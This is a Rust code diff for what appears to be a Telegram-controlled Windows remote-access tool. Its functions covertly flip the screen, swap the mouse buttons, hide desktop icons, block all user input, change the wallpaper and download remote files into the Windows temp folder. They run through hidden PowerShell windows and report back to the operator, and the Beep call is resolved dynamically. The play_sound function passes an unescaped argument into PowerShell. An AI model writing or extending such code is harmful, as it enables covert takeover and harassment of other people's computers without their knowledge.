@@ -2,10 +2,9 @@ use std::process::Command;
 use reqwest::blocking::Client;
 use crate::telegram::send_message;
 use windows::Win32::UI::WindowsAndMessaging::*;
-use windows::Win32::UI::Input::KeyboardAndMouse::BlockInput;
+use windows::Win32::System::LibraryLoader::{GetModuleHandleA, GetProcAddress};
 use windows::core::PCSTR;
 
-// #2: flip screen 180°
 pub fn screen_flip(client: &Client) {
     let ps = r#"
  $sig = '[DllImport("user32.dll")] public static extern int ChangeDisplaySettings(ref byte[] d, int f);'
@@ -17,30 +16,26 @@ pub fn screen_flip(client: &Client) {
  $t::ChangeDisplaySettings([ref]$m,0)
 "#;
     let _ = Command::new("powershell").args(["-WindowStyle","Hidden","-NoProfile","-Command", ps]).spawn();
-    send_message(client, "<b>Screen</b>\n<pre>flipped 180 degrees</pre>");
+    send_message(client, "<b>Screen</b>\n<pre>flipped 180</pre>");
 }
 
-// #3: swap mouse buttons — SystemParametersInfoW with newtype wraps
 pub fn swap_mouse(client: &Client) {
     unsafe {
         let _ = SystemParametersInfoW(
-            SYSTEM_PARAMETERS_INFO_ACTION(0x0021),
-            1,
-            None,
+            SYSTEM_PARAMETERS_INFO_ACTION(0x0021), 1, None,
             SYSTEM_PARAMETERS_INFO_UPDATE_FLAGS(0),
         );
     }
-    send_message(client, "<b>Mouse</b>\n<pre>buttons swapped</pre>");
+    send_message(client, "<b>Mouse</b>\n<pre>swapped</pre>");
 }
 
-// #6: hide desktop icons — FindWindowA returns HWND directly (not Result)
 pub fn hide_desktop(client: &Client) {
     unsafe {
         let progman = FindWindowA(PCSTR(b"Progman\0".as_ptr()), PCSTR::null());
         if progman.0 != 0 {
-            let defview = FindWindowExA(progman, None, PCSTR(b"SHELLDLL_DefView\0".as_ptr()), PCSTR::null());
-            if defview.0 != 0 {
-                let list = FindWindowExA(defview, None, PCSTR(b"SysListView32\0".as_ptr()), PCSTR::null());
+            let dv = FindWindowExA(progman, None, PCSTR(b"SHELLDLL_DefView\0".as_ptr()), PCSTR::null());
+            if dv.0 != 0 {
+                let list = FindWindowExA(dv, None, PCSTR(b"SysListView32\0".as_ptr()), PCSTR::null());
                 if list.0 != 0 {
                     let _ = ShowWindow(list, SW_HIDE);
                 }
@@ -50,89 +45,84 @@ pub fn hide_desktop(client: &Client) {
     send_message(client, "<b>Desktop</b>\n<pre>icons hidden</pre>");
 }
 
-// #7: change wallpaper — pvparam expects *mut not *const
+// FIX: wallpaper via PowerShell Registry + RUNDLL32
 pub fn set_wallpaper(client: &Client, path: &str) {
     if path.is_empty() {
         return send_message(client, "<b>Error</b>\n<pre>Usage: #wallpaper &lt;path&gt;</pre>");
     }
-    let path_w: Vec<u16> = path.encode_utf16().chain(std::iter::once(0)).collect();
-    unsafe {
-        let _ = SystemParametersInfoW(
-            SYSTEM_PARAMETERS_INFO_ACTION(0x0014),
-            0,
-            Some(path_w.as_ptr() as *mut _),
-            SYSTEM_PARAMETERS_INFO_UPDATE_FLAGS(0x01 | 0x02),
-        );
-    }
+    let ps = format!(
+        "Set-ItemProperty -Path 'HKCU:\\Control Panel\\Desktop' -Name Wallpaper -Value '{}'; RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters",
+        path.replace("'", "''")
+    );
+    let _ = Command::new("powershell")
+        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
+        .spawn();
     send_message(client, &format!("<b>Wallpaper</b>\n<pre>set to {}</pre>", path));
 }
 
-// #8: block input for N seconds
+// FIX: wallpaper from URL — download via Invoke-WebRequest in PS, then set
+pub fn set_wallpaper_url(client: &Client, url: &str) {
+    if url.is_empty() {
+        return send_message(client, "<b>Error</b>\n<pre>Usage: #wpu &lt;url&gt;</pre>");
+    }
+    let ps = format!(
+        "try {{ Invoke-WebRequest -Uri '{}' -OutFile 'C:\\Windows\\Temp\\wp.jpg' -UseBasicParsing; Set-ItemProperty -Path 'HKCU:\\Control Panel\\Desktop' -Name Wallpaper -Value 'C:\\Windows\\Temp\\wp.jpg'; RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters; Write-Output 'OK' }} catch {{ Write-Output 'FAIL' }}",
+        url.replace("'", "''")
+    );
+    let result = Command::new("powershell")
+        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
+        .output();
+    match result {
+        Ok(o) if String::from_utf8_lossy(&o.stdout).contains("OK") => {
+            send_message(client, "<b>Wallpaper</b>\n<pre>set from URL</pre>");
+        }
+        _ => send_message(client, "<b>Error</b>\n<pre>download or set failed</pre>"),
+    }
+}
+
+// FIX: block input
 pub fn block_input(client: &Client, args: &str) {
     let secs: u64 = args.parse().unwrap_or(10);
     if secs > 300 {
         return send_message(client, "<b>Error</b>\n<pre>max 300 seconds</pre>");
     }
     unsafe {
-        if BlockInput(true).is_err() {
-            return send_message(client, "<b>Error</b>\n<pre>BlockInput failed (needs admin)</pre>");
+        if windows::Win32::UI::Input::KeyboardAndMouse::BlockInput(true).is_err() {
+            return send_message(client, "<b>Error</b>\n<pre>needs admin</pre>");
         }
     }
-    let msg = format!("<b>Input blocked</b>\n<pre>for {} seconds</pre>", secs);
-    send_message(client, &msg);
+    send_message(client, &format!("<b>Input blocked</b>\n<pre>{}s</pre>", secs));
     std::thread::spawn(move || {
         std::thread::sleep(std::time::Duration::from_secs(secs));
-        unsafe { let _ = BlockInput(false); }
+        unsafe { let _ = windows::Win32::UI::Input::KeyboardAndMouse::BlockInput(false); }
     });
 }
 
-// wallpaper from URL — download + Registry + RUNDLL32
-pub fn set_wallpaper_url(client: &Client, url: &str) {
-    if url.is_empty() {
-        return send_message(client, "<b>Error</b>\n<pre>Usage: #wpu &lt;url&gt;</pre>");
-    }
-    send_message(client, "<b>Wallpaper</b>\n<pre>downloading from URL...</pre>");
-    match reqwest::blocking::get(url) {
-        Ok(resp) => {
-            if let Ok(bytes) = resp.bytes() {
-                let path = "C:\\Windows\\Temp\\wp.jpg";
-                if std::fs::write(path, &bytes).is_ok() {
-                    let ps = format!(
-                        "Set-ItemProperty -Path 'HKCU:\\Control Panel\\Desktop' -Name Wallpaper -Value '{}'; RUNDLL32.EXE user32.dll,UpdatePerUserSystemParameters ,1 ,True",
-                        path
-                    );
-                    let _ = std::process::Command::new("powershell")
-                        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
-                        .spawn();
-                    send_message(client, "<b>Wallpaper</b>\n<pre>set from URL</pre>");
-                } else {
-                    send_message(client, "<b>Error</b>\n<pre>failed to save image</pre>");
-                }
-            }
-        }
-        Err(e) => send_message(client, &format!("<b>Error</b>\n<pre>{}</pre>", e)),
-    }
-}
-
-// beep — PowerShell [console]::beep (reliable, no windows crate dep)
+// FIX: beep via dynamic Beep API from kernel32 — no console needed
 pub fn beep(client: &Client, args: &str) {
     let parts: Vec<&str> = args.split_whitespace().collect();
     let freq: u32 = parts.get(0).and_then(|s| s.parse().ok()).unwrap_or(800);
     let dur: u32 = parts.get(1).and_then(|s| s.parse().ok()).unwrap_or(500);
-    let ps = format!("[console]::beep({},{});", freq, dur);
-    let _ = std::process::Command::new("powershell")
-        .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
-        .spawn();
+    unsafe {
+        let k32 = b"kernel32.dll\0";
+        if let Ok(h) = GetModuleHandleA(PCSTR(k32.as_ptr() as *const u8)) {
+            let name = b"Beep\0";
+            if let Some(addr) = GetProcAddress(h, PCSTR(name.as_ptr() as *const u8)) {
+                let func: unsafe extern "system" fn(u32, u32) -> i32 = std::mem::transmute(addr);
+                let _ = func(freq, dur);
+            }
+        }
+    }
     send_message(client, &format!("<b>Beep</b>\n<pre>{}Hz {}ms</pre>", freq, dur));
 }
 
-// play sound — PowerShell Media.SoundPlayer (plays .wav files)
+// FIX: sound via System.Media.SoundPlayer (correct namespace)
 pub fn play_sound(client: &Client, args: &str) {
     if args.is_empty() {
         return send_message(client, "<b>Error</b>\n<pre>Usage: #sound &lt;path&gt;</pre>");
     }
-    let ps = format!("(New-Object Media.SoundPlayer '{}').PlaySync();", args);
-    let _ = std::process::Command::new("powershell")
+    let ps = format!("$p = New-Object System.Media.SoundPlayer '{}'; $p.PlaySync();", args);
+    let _ = Command::new("powershell")
         .args(["-NoProfile", "-WindowStyle", "Hidden", "-Command", &ps])
         .spawn();
     send_message(client, &format!("<b>Sound</b>\n<pre>playing {}</pre>", args));
